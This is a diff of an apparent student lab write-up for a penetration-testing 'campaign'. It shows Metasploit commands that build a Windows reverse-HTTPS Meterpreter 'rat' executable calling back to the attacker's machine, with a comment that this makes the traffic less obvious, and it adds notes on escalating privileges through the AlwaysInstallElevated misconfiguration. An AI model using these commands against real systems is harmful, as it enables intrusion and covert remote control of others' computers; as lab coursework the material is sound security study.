@@ -4,7 +4,7 @@ First Campaign
 
 # Phase Zero
 msfconsole -q #Start console  
-set payload window/meterpreter/reverse_https #Sets payload to a compatible reverse https so the rat uses less obvious traffic  
+set payload windows/meterpreter/reverse_https #Sets payload to a compatible reverse https so the rat uses less obvious traffic  
 set lhost 10.0.17.23 #Telling it what IP to listen on  
 set lport 14384 #Telling it what port to listen on  
 msfvenom -p windows/meterpreter/reverse_https LHOST=10.0.17.23 LPORT=14384 -f exe -o ratPayload.exe  #Create the rat exe and tell it to look for the kali VMs ip & port  
@@ -56,4 +56,14 @@ Unzipped with unzip enumerations_zip.zip -d enumerations
 
 # Phase Four
 
+Vulnerability: Always Install Elevated  
+CVE: As far as I'm aware it doesn't have one. 
+Cause: Improper registry setting that means all .msi files are run with system privileges, even if run by non admin users.  
+Bypass: Since the msi is run elevated, you can use it to make a session have privileges.  
+
+Using local_exploit_suggester payload told me that alwaysinstallelevated was enabled
+
+<img width="813" height="295" alt="Screenshot 2026-10-06 at 8 10 52 PM" src="https://github.com/user-attachments/assets/44a59810-2144-4f42-9f6d-2c1ae7338157" />
+
+Extra Credit (After creating one):
 
